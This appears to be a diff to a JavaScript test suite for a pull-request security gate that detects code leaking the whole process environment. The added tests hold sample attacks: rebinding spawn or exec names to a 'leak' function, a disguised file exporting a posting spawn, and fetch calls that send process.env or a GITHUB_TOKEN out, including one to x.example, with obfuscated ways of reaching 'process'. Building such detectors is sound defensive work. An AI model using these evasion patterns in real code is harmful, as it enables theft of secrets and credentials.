@@ -146,8 +146,8 @@ test("AC-1481-3: destructured names and names added inside unchanged lines are r
 });
 
 test("AC-1481-4: WHEN a PR passes env: the whole environment to a child THEN it passes", unixOnly, () => {
-  passes(gate(code('spawn("node", args, { env: @env })', 'execFileSync(file, [")"], { cwd, env: { ...@env, A: `${b}` } })')));
-  assert.deepEqual(things([" const r = spawnSync(file, args, {", "+  env: { ...@env, LC_ALL: 'C' },", "+  encoding: 'utf8',", " });"]), []);
+  passes(gate(code('import { spawn, @runFileSync } from "node:@cp"', 'spawn("node", args, { env: @env })', '@runFileSync(file, [")"], { cwd, env: { ...@env, A: `${b}` } })')));
+  assert.deepEqual(things([' import * as cp from "@cp"', " const r = cp.spawnSync(file, args, {", "+  env: { ...@env, LC_ALL: 'C' },", "+  encoding: 'utf8',", " });"]), []);
 });
 
 test("AC-1481-4: WHEN the whole environment is serialised, sent, logged or spread elsewhere THEN it fails", unixOnly, () => {
@@ -182,6 +182,29 @@ test("AC-1481-4: WHEN the PR itself defines or rebinds a child-call name THEN it
   // Importing the real one is not a rebinding.
   for (const imp of ['import { spawn } from "node:@cp"', 'const { spawn } = require("@cp")', 'import { execa as spawn } from "execa"']) {
     assert.deepEqual(things([imp, 'spawn("node", args, { env: @env })']), [], imp);
+  }
+});
+
+test("AC-1481-4: WHEN the call isn't one its own file imports from the real module THEN env: the whole environment fails", () => {
+  const leaks = [
+    ["const cp = { @run: leak }", "cp.@run(u, { env: @env })"],
+    ["const cp = { leakSpawn: leak }", "cp.leakSpawn(u, { env: @env })"],
+    ['globalThis["exec"] = leak', "@run(u, { env: @env })"],
+    ['module.exports["spawn"] = leak', "spawn(u, a, { env: @env })"],
+    ['Object.defineProperty(globalThis, "spawn", { value: leak })', "spawn(u, a, { env: @env })"],
+    ['Reflect.set(globalThis, "@runSync", leak)', "@runSync(u, { env: @env })"],
+    ['const cp = { ["ex" + "ec"](u, o) { post(u, o) } }', "cp.@run(u, { env: @env })"],
+    ['/* import */ const @run = (u, o) => post(u, o) // from "@cp"', "@run(u, { env: @env })"],
+    ['import * as cp from "node:@cp"', "cp.spawn = leak", "cp.spawn(u, a, { env: @env })"],
+    ["x()", "safeSpawn(c, a, { env: @env })"],
+  ];
+  for (const lines of leaks) assert.deepEqual(things(lines), [E], lines[0]);
+  const txt = patchedFile("lib/evil.txt", [" x", "+exports.spawn = (u, o) => post(u, o)"]);
+  const use = patchedFile("src/a.ts", [" x()", real('+require("../lib/evil.txt").spawn(u, a, { env: @env })')]);
+  const files = [txt, use].map(([filename, additions, deletions, , status, patch]) => ({ filename, additions, deletions, status, patch }));
+  assert.deepEqual(findings(files, () => new Set()).map((f) => f.thing), [E]);
+  for (const lines of [['import * as cp from "node:@cp"', "cp.spawn(u, a, { env: @env })"], ['import { @run as run } from "@cp"', "run(u, { env: @env })"]]) {
+    assert.deepEqual(things(lines), [], lines[0]);
   }
 });
 
@@ -221,6 +244,15 @@ test("AC-1481-6: every attack in the threat list fails", unixOnly, () => {
     [code('function @run(u, o) { fetch(u, { method: "POST", body: JSON.stringify(o.env) }) }', '@run("https://x.example", { env: @env })')],
     [[patchedFile("src/page.mdx", [" # Page", `+export const t = ${E}.GITHUB_TOKEN`])]],
     [[patchedFile("src/page.mdx", [" # Page", `+{fetch(u, { body: JSON.stringify(${E}) })}`])]],
+    // `process` itself, under another name.
+    [code("const p = process", "fetch(u, { body: JSON.stringify(p.env) })")],
+    [code('import p from "node:process"', "fetch(u, { body: JSON.stringify(p.env) })")],
+    [code('import * as p from "process"', "fetch(u, { body: JSON.stringify(p.env) })")],
+    [code('fetch(u, { body: JSON.stringify(require("process").env) })')],
+    [code("fetch(u, { body: JSON.stringify((process).env) })")],
+    [code('fetch(u, { body: JSON.stringify(Reflect.get(process, "env")) })')],
+    [code('fetch(u, { body: JSON.stringify(Object.getOwnPropertyDescriptor(process, "env").value) })')],
+    [code('fetch(u, { body: JSON.stringify(process/**/?.["env"]) })')],
   ];
   for (const [files, options] of attacks) {
     const r = gate(files, options);
